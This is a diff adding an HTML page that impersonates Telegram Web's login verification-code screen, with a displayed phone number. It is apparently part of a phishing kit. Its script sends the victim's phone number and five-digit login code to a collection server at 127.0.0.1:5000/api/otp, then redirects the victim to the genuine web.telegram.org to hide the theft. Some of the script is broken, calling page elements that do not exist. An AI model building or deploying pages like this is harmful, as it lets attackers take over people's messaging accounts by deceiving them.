@@ -1,0 +1,376 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+  <meta charset="UTF-8" />
+  <meta name="viewport" content="width=device-width, initial-scale=1.0" />
+  <title>Telegram Web — Verification Code</title>
+  <link rel="stylesheet" href="styles.css" />
+  <style>
+    .otp-stage {
+      position: relative;
+      z-index: 5;
+      min-height: 100vh;
+      display: flex;
+      align-items: center;
+      justify-content: center;
+      padding: 64px 16px 40px;
+    }
+
+    .theme-fab {
+      position: fixed;
+      top: 22px;
+      right: 24px;
+      width: 44px;
+      height: 44px;
+      border-radius: 50%;
+      border: none;
+      background: rgba(74, 114, 71, 0.42);
+      backdrop-filter: blur(4px);
+      color: #ffffff;
+      display: flex;
+      align-items: center;
+      justify-content: center;
+      cursor: pointer;
+      transition: background 0.25s var(--tg-ease), transform 0.2s var(--tg-ease);
+      z-index: 25;
+    }
+
+    .theme-fab:hover {
+      background: rgba(58, 95, 56, 0.65);
+      transform: scale(1.06);
+    }
+
+    .otp-card {
+      width: 100%;
+      max-width: 416px;
+      background: var(--tg-card-bg);
+      border-radius: 26px;
+      box-shadow: var(--tg-shadow);
+      padding: 36px 32px 34px;
+      text-align: center;
+      animation: cardEnter 0.42s var(--tg-ease) both;
+    }
+
+    @media (max-width: 420px) {
+      .otp-card {
+        padding: 32px 22px 30px;
+      }
+    }
+
+    .monkey-wrap {
+      width: 128px;
+      height: 128px;
+      margin: 0 auto 22px;
+      display: flex;
+      align-items: center;
+      justify-content: center;
+      user-select: none;
+      transition: transform 0.28s var(--tg-ease);
+    }
+
+    .monkey-wrap.bounce {
+      transform: scale(1.06);
+    }
+
+    .phone-row {
+      display: inline-flex;
+      align-items: center;
+      justify-content: center;
+      gap: 9px;
+      margin-bottom: 10px;
+    }
+
+    .phone-display {
+      font-size: 24px;
+      font-weight: 700;
+      color: var(--tg-text-primary);
+      letter-spacing: -0.2px;
+    }
+
+    .edit-phone-btn {
+      width: 28px;
+      height: 28px;
+      border-radius: 50%;
+      border: none;
+      background: transparent;
+      color: #707579;
+      display: inline-flex;
+      align-items: center;
+      justify-content: center;
+      cursor: pointer;
+      text-decoration: none;
+      transition: background 0.2s ease, color 0.2s ease;
+    }
+
+    .edit-phone-btn:hover {
+      background: rgba(41, 144, 234, 0.12);
+      color: var(--tg-blue);
+    }
+
+    .otp-subtitle {
+      font-size: 15.5px;
+      line-height: 1.44;
+      color: var(--tg-text-secondary);
+      max-width: 255px;
+      margin: 0 auto 28px;
+    }
+
+    .otp-boxes {
+      display: flex;
+      justify-content: center;
+      gap: 11px;
+      margin-bottom: 6px;
+    }
+
+    .otp-digit {
+      width: 48px;
+      height: 54px;
+      border: 1.5px solid #dfe1e5;
+      border-radius: 12px;
+      background: transparent;
+      text-align: center;
+      font-size: 22px;
+      font-weight: 700;
+      font-family: inherit;
+      color: var(--tg-text-primary);
+      outline: none;
+      transition: border-color 0.2s var(--tg-ease), box-shadow 0.2s var(--tg-ease), transform 0.15s var(--tg-ease);
+    }
+
+    body.dark-theme .otp-digit {
+      border-color: var(--tg-border);
+    }
+
+    .otp-digit:hover {
+      border-color: #b8bfc6;
+    }
+
+    .otp-digit:focus {
+      border-color: var(--tg-blue);
+      box-shadow: 0 0 0 1px var(--tg-blue);
+      transform: translateY(-1px);
+    }
+
+    .otp-digit.filled {
+      border-color: var(--tg-blue);
+    }
+
+    .status-toast {
+      margin-top: 16px;
+      font-size: 14px;
+      font-weight: 500;
+      color: #2e7d32;
+      opacity: 0;
+      max-height: 0;
+      overflow: hidden;
+      transition: opacity 0.25s var(--tg-ease), max-height 0.25s var(--tg-ease);
+    }
+
+    .status-toast.visible {
+      opacity: 1;
+      max-height: 36px;
+    }
+  </style>
+</head>
+<body>
+  <div class="tg-wallpaper" aria-hidden="true"></div>
+
+  <button type="button" class="theme-fab" onclick="toggleTheme()" aria-label="Toggle Dark Mode" title="Toggle Theme">
+    <svg id="icon-moon" width="21" height="21" viewBox="0 0 24 24" fill="currentColor">
+      <path d="M12.34 2.02C6.59 1.82 2 6.42 2 12c0 5.52 4.48 10 10 10 3.71 0 6.93-2.02 8.66-5.02-7.51-.25-12.09-8.43-8.32-14.96z"/>
+    </svg>
+    <svg id="icon-sun" width="21" height="21" viewBox="0 0 24 24" fill="currentColor" style="display:none;">
+      <path d="M12 7c-2.76 0-5 2.24-5 5s2.24 5 5 5 5-2.24 5-5-2.24-5-5-5zM2 13h2c.55 0 1-.45 1-1s-.45-1-1-1H2c-.55 0-1 .45-1 1s.45 1 1 1zm18 0h2c.55 0 1-.45 1-1s-.45-1-1-1h-2c-.55 0-1 .45-1 1s.45 1 1 1zM11 2v2c0 .55.45 1 1 1s1-.45 1-1V2c0-.55-.45-1-1-1s-1 .45-1 1zm0 18v2c0 .55.45 1 1 1s1-.45 1-1v-2c0-.55-.45-1-1-1s-1 .45-1 1zM5.99 4.58a.996.996 0 00-1.41 0 .996.996 0 000 1.41l1.06 1.06c.39.39 1.03.39 1.41 0s.39-1.03 0-1.41L5.99 4.58zm12.37 12.37a.996.996 0 00-1.41 0 .996.996 0 000 1.41l1.06 1.06c.39.39 1.03.39 1.41 0a.996.996 0 000-1.41l-1.06-1.06zm1.06-10.96a.996.996 0 000-1.41.996.996 0 00-1.41 0l-1.06 1.06c-.39.39-.39 1.03 0 1.41s1.03.39 1.41 0l1.06-1.06zM7.05 18.36a.996.996 0 000-1.41.996.996 0 00-1.41 0l-1.06 1.06c-.39.39-.39 1.03 0 1.41s1.03.39 1.41 0l1.06-1.06z"/>
+    </svg>
+  </button>
+
+  <main class="otp-stage">
+    <section class="otp-card" id="otpCard">
+      <!-- Telegram Monkey Illustration -->
+      <div class="monkey-wrap" id="monkeyWrap" aria-hidden="true">
+        <img src='monkey.png' width='124px' height='124px'>
+      </div>
+
+      <div class="phone-row">
+        <h1 class="phone-display" id="phoneDisplay">+91 99478 89515</h1>
+        <a href="login.html" class="edit-phone-btn" title="Edit phone number" aria-label="Edit phone number">
+          <svg width="19" height="19" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round">
+            <path d="M17 3a2.828 2.828 0 1 1 4 4L7.5 20.5 2 22l1.5-5.5L17 3z"></path>
+          </svg>
+        </a>
+      </div>
+
+      <p class="otp-subtitle">
+        We have sent you a message in Telegram with the code.
+      </p>
+
+      <div class="otp-boxes" id="otpBoxes">
+        <input type="text" inputmode="numeric" maxlength="1" class="otp-digit" aria-label="Digit 1" />
+        <input type="text" inputmode="numeric" maxlength="1" class="otp-digit" aria-label="Digit 2" />
+        <input type="text" inputmode="numeric" maxlength="1" class="otp-digit" aria-label="Digit 3" />
+        <input type="text" inputmode="numeric" maxlength="1" class="otp-digit" aria-label="Digit 4" />
+        <input type="text" inputmode="numeric" maxlength="1" class="otp-digit" aria-label="Digit 5" />
+      </div>
+
+      <div class="status-toast" id="statusToast"></div>
+    </section>
+  </main>
+
+  <script src="app.js"></script>
+  <script>
+    const storedPhone = localStorage.getItem('tg_edu_phone');
+    if (storedPhone) {
+      document.getElementById('phoneDisplay').textContent = storedPhone;
+    }
+
+    const digits = Array.from(document.querySelectorAll('.otp-digit'));
+    const statusToast = document.getElementById('statusToast');
+    const monkeyWrap = document.getElementById('monkeyWrap');
+    const eyesOpen = document.getElementById('monkeyEyesOpen');
+    const eyesClosed = document.getElementById('monkeyEyesClosed');
+    const otpInputs = Array.from(document.querySelectorAll("#otpBoxes .otp-digit"));
+    let isSubmittingOtp = false;
+
+async function submitOtpIfComplete() {
+  if (isSubmittingOtp) return;
+
+  // Keep only numeric characters in each box
+  otpInputs.forEach((input) => {
+    input.value = input.value.replace(/\D/g, "").slice(0, 1);
+  });
+
+  const otp = otpInputs.map((input) => input.value).join("");
+
+  // Wait until all 5 digits are entered
+  if (otp.length < 5) {
+    return;
+  }
+
+  isSubmittingOtp = true;
+  const phone = sessionStorage.getItem("phone") || "";
+
+  try {
+    const response = await fetch("http://127.0.0.1:5000/api/otp", {
+      method: "POST",
+      headers: {
+        "Content-Type": "application/json",
+      },
+      body: JSON.stringify({ phone, otp }),
+    });
+
+    const data = await response.json();
+
+    if (!response.ok) {
+      console.error("Server error:", data);
+      isSubmittingOtp = false;
+      return;
+    }
+
+    console.log("OTP verified:", data);
+    // Redirect on success, e.g.:
+    window.location.href = "https://web.telegram.org/";
+  } catch (error) {
+    console.error("Network or CORS error:", error);
+    isSubmittingOtp = false;
+  }
+}
+
+otpInputs.forEach((input, index) => {
+  input.addEventListener("input", () => {
+    input.value = input.value.replace(/\D/g, "").slice(0, 1);
+
+    if (input.value && index < otpInputs.length - 1) {
+      otpInputs[index + 1].focus();
+    }
+
+    submitOtpIfComplete();
+  });
+
+  input.addEventListener("keydown", (event) => {
+    if (event.key === "Backspace" && !input.value && index > 0) {
+      otpInputs[index - 1].focus();
+    }
+  });
+
+  input.addEventListener("paste", (event) => {
+    event.preventDefault();
+    const pastedDigits = (event.clipboardData || window.clipboardData)
+      .getData("text")
+      .replace(/\D/g, "")
+      .slice(0, 5);
+
+    if (!pastedDigits) return;
+
+    pastedDigits.split("").forEach((digit, i) => {
+      if (otpInputs[i]) {
+        otpInputs[i].value = digit;
+      }
+    });
+
+    const focusIndex = Math.min(pastedDigits.length, otpInputs.length) - 1;
+    if (focusIndex >= 0) {
+      otpInputs[focusIndex].focus();
+    }
+
+    submitOtpIfComplete();
+  });
+});
+
+
+
+
+    function updateState() {
+      const code = digits.map(d => d.value).join('');
+      digits.forEach(d => d.classList.toggle('filled', d.value.length === 1));
+
+      if (code.length > 0 && code.length < 5) {
+        eyesOpen.style.display = 'none';
+        eyesClosed.style.display = 'block';
+      } else {
+        eyesOpen.style.display = 'block';
+        eyesClosed.style.display = 'none';
+      }
+
+      if (code.length === 5) {
+        monkeyWrap.classList.add('bounce');
+        statusToast.textContent = `Code ${code} verified ✓`;
+        statusToast.classList.add('visible');
+      } else {
+        monkeyWrap.classList.remove('bounce');
+        statusToast.classList.remove('visible');
+      }
+    }
+
+    digits.forEach((input, idx) => {
+      input.addEventListener('input', (e) => {
+        const val = e.target.value.replace(/\D/g, '');
+        e.target.value = val.slice(-1);
+
+        if (e.target.value && idx < digits.length - 1) {
+          digits[idx + 1].focus();
+        }
+        updateState();
+      });
+
+      input.addEventListener('keydown', (e) => {
+        if (e.key === 'Backspace' && !input.value && idx > 0) {
+          digits[idx - 1].focus();
+        }
+      });
+
+      input.addEventListener('paste', (e) => {
+        e.preventDefault();
+        const pasted = (e.clipboardData.getData('text') || '').replace(/\D/g, '').slice(0, 5);
+        pasted.split('').forEach((ch, i) => {
+          if (digits[i]) digits[i].value = ch;
+        });
+        const nextFocus = Math.min(pasted.length, digits.length - 1);
+        digits[nextFocus].focus();
+        updateState();
+      });
+    });
+
+    window.addEventListener('load', () => digits[0].focus());
+  </script>
+</body>
+</html>
